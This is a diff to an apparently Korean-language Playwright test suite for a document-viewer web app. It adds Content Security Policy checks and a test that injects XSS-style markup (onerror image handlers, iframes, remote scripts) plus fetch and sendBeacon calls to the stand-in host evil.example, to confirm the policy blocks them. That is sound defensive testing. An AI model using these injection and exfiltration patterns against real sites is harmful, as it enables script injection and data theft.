@@ -24,7 +24,7 @@ class App:
         c=await s.b.new_context(locale=loc,viewport={'width':w,'height':h},service_workers=sw,accept_downloads=True,**k);s.ctx.append(c);c.err=[]
         if not net:await c.route(lambda u:not u.startswith((U,'blob:','data:')),lambda r:r.abort())
         for i in init:await c.add_init_script(i)
-        p=await c.new_page();p.on('pageerror',lambda e:c.err.append(str(e)))
+        p=await c.new_page();p.on('pageerror',lambda e:c.err.append(str(e)));c.csp=[];c.on('console',lambda m:c.csp.append(m.text[:300])if'Content Security Policy'in m.text else None)
         if pre:await pre(p)
         await p.goto(U);await p.wait_for_function('window.moaGuard&&window.moaPair');return p
     async def open(s,p,f):
@@ -79,6 +79,16 @@ async def 진짜_부품의_지문(a):
     p=await a.new(net=True)
     r=await p.evaluate("""(async()=>{const o={};for(const u of partList().filter(u=>u.includes('@audio')&&!u.includes('/src/')))o[u.split('/')[5]]=typeof(await import(u)).decoder;
       const R=await import(new URL('pair-read.js',document.baseURI)),c=document.createElement('canvas');c.width=900;c.height=160;const x=c.getContext('2d');x.fillStyle='#fff';x.fillRect(0,0,900,160);x.fillStyle='#000';x.font='64px sans-serif';x.fillText('Judgment 2026',40,100);o.ocr=(await R.ocr(c,'en')).text.trim();return o})()""");eq([v for k,v in r.items()if k!='ocr'],['function','function'],'소리 부품');assert'Judgment'in r['ocr'],r
+@test
+async def 진짜_부품이_보안_정책_아래에서_돈다(a):
+    # HEIC 부품은 일꾼 안에서 글을 함수로 만든다. 정책이 그것을 막으면 아이폰 사진이 열리지 않는다. 사진 머리만 흉내 내어 해독기까지 닿는지 본다
+    if online('https://cdn.jsdelivr.net/npm/utif@3.1.0/package.json')is None:return'건너뜀: 외부 부품을 받을 수 없는 곳'
+    p=await a.new(net=True)
+    r=await p.evaluate("""async()=>{const o={};await new Promise((k,n)=>{const s=document.createElement('script');s.src='https://cdn.jsdelivr.net/npm/heic2any@0.0.4/dist/heic2any.min.js';s.onload=k;s.onerror=n;document.head.append(s)});
+      const b=new Uint8Array(64),t='ftypheic';b[3]=24;for(let i=0;i<8;i++)b[4+i]=t.charCodeAt(i);o.heic=await Promise.race([heic2any({blob:new Blob([b],{type:'image/heic'})}).then(()=>'ok',e=>JSON.stringify(e)+String(e?.message||'')),new Promise(k=>setTimeout(()=>k('답이 없다'),30000))]);
+      o.sample=await fetch('https://huggingface.co/datasets/Xenova/transformers.js-docs/resolve/main/jfk.wav').then(async r=>(await r.arrayBuffer()).byteLength>1000,e=>String(e));o.font=[...document.styleSheets].some(x=>x.href?.includes('fonts.googleapis'));return o}""")
+    assert'LIBHEIF'in r['heic'].upper(),r;assert r['font'],'글꼴';print('   ',r,flush=True)
+    assert r['sample']is True or ED,r
 @test
 async def 보관해_둔_부품도_견준다(a):
     if ED:return'건너뜀: 설치형에만 있다'
@@ -1032,6 +1042,16 @@ async def 저장된_웹_페이지를_연다(a):
 # 한컴이 공개 문서에서 화면, 설명서, 도움말, 소스에 모두 적으라고 정한 문장. 한 글자도 바꾸지 않는다
 HANCOM='본 제품은 한글과컴퓨터의 \u1112\u119e\u11ab글 문서 파일(.hwp) 공개 문서를 참고하여 개발하였습니다.'
 @test
+async def 문서가_밖으로_연결하지_못한다(a):
+    # 걸러 내기가 뚫려 나쁜 코드가 화면에 들어왔다고 치고, 바깥 주소로 나가는 길이 막히는지 본다
+    if ED:return'건너뜀: 공개판에만 있다'
+    for f in('','wide.html','rec.html','pair.html'):
+        p=await a.new();await p.goto(U+f);await p.wait_for_timeout(600);hit=[];await p.context.unroute_all();await p.context.route('**/*',lambda r:(hit.append(r.request.url),r.abort())[1]if'evil.example'in r.request.url else r.continue_())
+        r=await p.evaluate("""async()=>{const V=[];document.addEventListener('securitypolicyviolation',e=>V.push(e.effectiveDirective));window.RAN=0;const d=document.createElement('div');d.innerHTML='<img src="https://evil.example/a.png" onerror="RAN=1"><img src="data:x" onerror="RAN=1"><iframe src="https://evil.example/f"></iframe><video src="https://evil.example/v.mp4"></video><object data="https://evil.example/o"></object>';document.body.append(d);
+          const s=document.createElement('script');s.textContent='RAN=2';document.body.append(s);const x=document.createElement('script');x.src='https://evil.example/x.js';document.body.append(x);
+          let sent=false;try{await fetch('https://evil.example/?d=1',{mode:'no-cors'});sent=true}catch{}navigator.sendBeacon('https://evil.example/b','x');await new Promise(r=>setTimeout(r,700));return[RAN,sent,new Set(V).size>=5]}""")
+        eq([r,hit],[[0,False,True],[]],f or'index.html');p.context.csp.clear()
+@test
 async def 고지와_라이선스와_접속_기록을_알린다(a):
     rd=lambda f:(ROOT/f).read_text(encoding='utf-8');M={f:json.loads(rd('lib/'+f))['md']for f in('manual.json','manual-en.json')}
     for f in['index.html','wide.html','parser.js']+([]if ED else['rec.html','guide.html','README.md','README.en.md']):assert HANCOM in rd(f),f+'에 한컴 고지 문장이 없다'
@@ -1100,7 +1120,10 @@ async def main():
             if want and not any(w in f.__name__ for w in want):continue
             for go in(1,2): # 느린 기계에서 어쩌다 늦는 것과 진짜 하자를 가르려고 한 번 더 해 본다
                 b=await pw.chromium.launch();a=App(b)
-                try:r=await asyncio.wait_for(f(a),150);print('○',f.__name__,r or'','(두 번째에 통과)'if go==2 else'',flush=True);break
+                try:
+                    r=await asyncio.wait_for(f(a),150);V=[x for c in a.ctx for x in getattr(c,'csp',[])]
+                    assert not V,'보안 정책에 걸렸다: '+V[0]
+                    print('○',f.__name__,r or'','(두 번째에 통과)'if go==2 else'',flush=True);break
                 except Exception as e:
                     m=str(e).split('\n')[0][:300]or type(e).__name__;tb=traceback.extract_tb(e.__traceback__);ln=[x.lineno for x in tb if x.filename.endswith('run.py')];
                     if go==2:fail+=1;print('✗',f.__name__,m,'줄',ln[-1:],flush=True)
